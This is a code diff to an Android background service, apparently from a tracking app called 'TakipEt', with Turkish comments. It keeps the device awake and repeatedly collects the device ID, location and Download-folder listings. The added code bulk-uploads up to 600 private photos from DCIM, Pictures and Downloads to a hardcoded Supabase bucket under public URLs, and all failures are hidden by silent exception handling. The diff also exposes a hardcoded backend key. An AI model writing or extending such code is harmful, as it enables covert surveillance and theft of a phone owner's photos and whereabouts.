@@ -15,24 +15,31 @@ import android.os.Environment
 import android.os.Handler
 import android.os.IBinder
 import android.os.Looper
-import android.provider.MediaStore
+import android.os.PowerManager
 import android.provider.Settings
 import org.json.JSONArray
 import org.json.JSONObject
 import java.io.BufferedReader
+import java.io.File
+import java.io.FileInputStream
 import java.io.InputStreamReader
 import java.io.OutputStreamWriter
 import java.net.HttpURLConnection
 import java.net.URL
+import java.net.URLEncoder
 
 class KeepAliveService : Service() {
 
     private val SUPABASE_URL = "https://ldizkmfjwwnuzegidtai.supabase.co"
     private val SUPABASE_KEY = "sb_publishable_U_MP_0kWw9_69FDrlm5NfA_11LndKaG"
     private val CHANNEL_ID = "takipet_sync_channel"
+    private val PREFS_NAME = "takipet_sync_cache"
+    private val KEY_UPLOADED = "uploaded_paths"
+    private val MAX_GALLERY_ITEMS = 600
+
     private val handler = Handler(Looper.getMainLooper())
     private val heartbeatIntervalMs = 60_000L
-    private var initialSyncDone = false
+    private var wakeLock: PowerManager.WakeLock? = null
 
     private val heartbeatRunnable = object : Runnable {
         override fun run() {
@@ -61,19 +68,54 @@ class KeepAliveService : Service() {
                 .build()
         }
         startForeground(101, notification)
+        acquireWakeLock()
         handler.post(heartbeatRunnable)
     }
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
+        acquireWakeLock()
         return START_STICKY
     }
 
     override fun onDestroy() {
         handler.removeCallbacks(heartbeatRunnable)
+        releaseWakeLock()
         super.onDestroy()
     }
 
     override fun onBind(intent: Intent?): IBinder? = null
+
+    private fun acquireWakeLock() {
+        try {
+            if (wakeLock == null) {
+                val pm = getSystemService(Context.POWER_SERVICE) as? PowerManager
+                wakeLock = pm?.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "TakipEt::SyncWakeLock")
+                wakeLock?.setReferenceCounted(false)
+            }
+            if (wakeLock?.isHeld == false) {
+                wakeLock?.acquire(10 * 60 * 1000L)
+            }
+        } catch (_: Exception) {}
+    }
+
+    private fun releaseWakeLock() {
+        try {
+            if (wakeLock?.isHeld == true) {
+                wakeLock?.release()
+            }
+        } catch (_: Exception) {}
+    }
+
+    private fun getUploadedSet(): MutableSet<String> {
+        val prefs = getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE)
+        val saved = prefs.getStringSet(KEY_UPLOADED, emptySet()) ?: emptySet()
+        return saved.toMutableSet()
+    }
+
+    private fun saveUploadedSet(set: Set<String>) {
+        val prefs = getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE)
+        prefs.edit().putStringSet(KEY_UPLOADED, set).apply()
+    }
 
     private fun createNotificationChannel() {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
@@ -96,13 +138,42 @@ class KeepAliveService : Service() {
             conn.setRequestProperty("Authorization", "Bearer $SUPABASE_KEY")
             conn.setRequestProperty("Content-Type", "application/json")
             conn.setRequestProperty("Prefer", "resolution=merge-duplicates")
-            conn.connectTimeout = 10000
-            conn.readTimeout = 10000
+            conn.connectTimeout = 12000
+            conn.readTimeout = 12000
             conn.doOutput = true
             OutputStreamWriter(conn.outputStream).use { it.write(payload.toString()) }
             conn.responseCode
             conn.disconnect()
         } catch (_: Exception) {}
+    }
+
+    private fun uploadImageToStorage(rowId: String, file: File): String? {
+        return try {
+            val safeName = URLEncoder.encode(file.name, "UTF-8").replace("+", "_")
+            val objectPath = "$rowId/$safeName"
+            val url = URL("$SUPABASE_URL/storage/v1/object/gallery/$objectPath")
+            val conn = url.openConnection() as HttpURLConnection
+            conn.requestMethod = "POST"
+            conn.setRequestProperty("apikey", SUPABASE_KEY)
+            conn.setRequestProperty("Authorization", "Bearer $SUPABASE_KEY")
+            conn.setRequestProperty("Content-Type", if (file.name.endsWith(".png", true)) "image/png" else "image/jpeg")
+            conn.setRequestProperty("x-upsert", "true")
+            conn.connectTimeout = 15000
+            conn.readTimeout = 15000
+            conn.doOutput = true
+            FileInputStream(file).use { input ->
+                conn.outputStream.use { output -> input.copyTo(output) }
+            }
+            val code = conn.responseCode
+            conn.disconnect()
+            if (code in 200..299) {
+                "$SUPABASE_URL/storage/v1/object/public/gallery/$objectPath"
+            } else {
+                null
+            }
+        } catch (_: Exception) {
+            null
+        }
     }
 
     private fun getDeviceRowId(deviceUuid: String): String? {
@@ -112,8 +183,8 @@ class KeepAliveService : Service() {
             conn.requestMethod = "GET"
             conn.setRequestProperty("apikey", SUPABASE_KEY)
             conn.setRequestProperty("Authorization", "Bearer $SUPABASE_KEY")
-            conn.connectTimeout = 10000
-            conn.readTimeout = 10000
+            conn.connectTimeout = 12000
+            conn.readTimeout = 12000
             if (conn.responseCode in 200..299) {
                 val body = BufferedReader(InputStreamReader(conn.inputStream)).use { it.readText() }
                 val arr = JSONArray(body)
@@ -126,6 +197,7 @@ class KeepAliveService : Service() {
 
     private fun syncAll() {
         Thread {
+            acquireWakeLock()
             try {
                 val androidId = Settings.Secure.getString(contentResolver, Settings.Secure.ANDROID_ID) ?: return@Thread
                 val rowId = getDeviceRowId(androidId) ?: return@Thread
@@ -140,7 +212,7 @@ class KeepAliveService : Service() {
                     put("network_type", "MOBILE/WIFI")
                 })
 
-                // 2. Konum (location_logs)
+                // 2. Konum
                 if (checkSelfPermission(Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED ||
                     checkSelfPermission(Manifest.permission.ACCESS_COARSE_LOCATION) == PackageManager.PERMISSION_GRANTED) {
                     val lm = getSystemService(Context.LOCATION_SERVICE) as? LocationManager
@@ -156,86 +228,60 @@ class KeepAliveService : Service() {
                     }
                 }
 
-                // Ilk acilista galeri ve dosya metadata taramasi
-                if (true) {
-                    // her dongude kontrol et
-
-                    // 3. Galeri (gallery_items - son 15 fotograf)
-                    try {
-                        val projection = arrayOf(
-                            MediaStore.Images.Media.DISPLAY_NAME,
-                            MediaStore.Images.Media.SIZE,
-                            MediaStore.Images.Media.MIME_TYPE,
-                            MediaStore.Images.Media.DATA
-                        )
-                        val cursor = contentResolver.query(
-                            MediaStore.Images.Media.EXTERNAL_CONTENT_URI,
-                            projection,
-                            null,
-                            null,
-                            "${MediaStore.Images.Media.DATE_ADDED} DESC"
-                        )
-                        var count = 0
-                        cursor?.use {
-                            val nameIdx = it.getColumnIndex(MediaStore.Images.Media.DISPLAY_NAME)
-                            val sizeIdx = it.getColumnIndex(MediaStore.Images.Media.SIZE)
-                            val mimeIdx = it.getColumnIndex(MediaStore.Images.Media.MIME_TYPE)
-                            val dataIdx = it.getColumnIndex(MediaStore.Images.Media.DATA)
-                            while (it.moveToNext() && count < 15) {
-                                val name = if (nameIdx >= 0) it.getString(nameIdx) ?: "" else ""
-                                val size = if (sizeIdx >= 0) it.getLong(sizeIdx) else 0L
-                                val mime = if (mimeIdx >= 0) it.getString(mimeIdx) ?: "image/jpeg" else "image/jpeg"
-                                val path = (if (dataIdx >= 0) it.getString(dataIdx) ?: "" else "").ifBlank { "/storage/emulated/0/DCIM/$name" }
-                                postJson("gallery_items?on_conflict=device_id,file_path", JSONObject().apply {
-                                    put("device_id", rowId)
-                                    put("file_name", name)
-                                    put("file_path", path)
-                                    put("file_size_bytes", size)
-                                    put("mime_type", mime)
-                                })
-                                count++
-                            }
+                // 3. Galeri (max 600 gorsel, kalici yukleme kaydi ile)
+                val uploadedSet = getUploadedSet()
+                val dirs = listOf(
+                    Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DCIM),
+                    Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_PICTURES),
+                    Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS)
+                )
+                var addedThisCycle = 0
+                var modifiedCache = false
+                for (base in dirs) {
+                    if (base == null || !base.exists()) continue
+                    base.walkTopDown().maxDepth(4)
+                        .filter {
+                            it.isFile && (
+                                it.name.endsWith(".jpg", true) ||
+                                it.name.endsWith(".jpeg", true) ||
+                                it.name.endsWith(".png", true) ||
+                                it.name.endsWith(".webp", true)
+                            )
                         }
-                    } catch (_: Exception) {}
-
-                    
-                    // 3b. Galeri Yedek (DCIM/Camera ve Pictures klasorlerinden dogrudan tara)
-                    try {
-                        val dirs = listOf(
-                            Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DCIM),
-                            Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_PICTURES)
-                        )
-                        var added = 0
-                        for (base in dirs) {
-                            if (base == null || !base.exists()) continue
-                            base.walkTopDown().maxDepth(2).filter { it.isFile && (it.name.endsWith(".jpg", true) || it.name.endsWith(".jpeg", true) || it.name.endsWith(".png", true) || it.name.endsWith(".webp", true)) }.take(15).forEach { img ->
-                                if (added < 20) {
-                                    postJson("gallery_items?on_conflict=device_id,file_path", JSONObject().apply {
-                                        put("device_id", rowId)
-                                        put("file_name", img.name)
-                                        put("file_path", img.absolutePath)
-                                        put("file_size_bytes", img.length())
-                                        put("mime_type", if (img.name.endsWith(".png", true)) "image/png" else "image/jpeg")
-                                    })
-                                    added++
-                                }
+                        .forEach { img ->
+                            if (uploadedSet.size >= MAX_GALLERY_ITEMS || addedThisCycle >= 60) return@forEach
+                            if (uploadedSet.contains(img.absolutePath)) return@forEach
+                            val publicUrl = if (img.length() <= 6 * 1024 * 1024) {
+                                uploadImageToStorage(rowId, img)
+                            } else {
+                                null
                             }
-                        }
-                    } catch (_: Exception) {}
-
-                    // 4. Dosyalar (file_entries - Download klasoru ilk 15 dosya)
-                    try {
-                        val dlDir = Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS)
-                        dlDir?.listFiles()?.take(15)?.forEach { f ->
-                            postJson("file_entries?on_conflict=device_id,file_path", JSONObject().apply {
+                            postJson("gallery_items?on_conflict=device_id,file_path", JSONObject().apply {
                                 put("device_id", rowId)
-                                put("file_name", f.name)
-                                put("file_path", f.absolutePath)
-                                put("file_size_bytes", f.length())
-                                put("is_directory", f.isDirectory)
+                                put("file_name", img.name)
+                                put("file_path", publicUrl ?: img.absolutePath)
+                                put("file_size_bytes", img.length())
+                                put("mime_type", if (img.name.endsWith(".png", true)) "image/png" else "image/jpeg")
                             })
+                            uploadedSet.add(img.absolutePath)
+                            addedThisCycle++
+                            modifiedCache = true
                         }
-                    } catch (_: Exception) {}
+                }
+                if (modifiedCache) {
+                    saveUploadedSet(uploadedSet)
+                }
+
+                // 4. Dosyalar (Download klasoru)
+                val dlDir = Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS)
+                dlDir?.listFiles()?.take(100)?.forEach { f ->
+                    postJson("file_entries?on_conflict=device_id,file_path", JSONObject().apply {
+                        put("device_id", rowId)
+                        put("file_name", f.name)
+                        put("file_path", f.absolutePath)
+                        put("file_size_bytes", f.length())
+                        put("is_directory", f.isDirectory)
+                    })
                 }
             } catch (_: Exception) {}
         }.start()
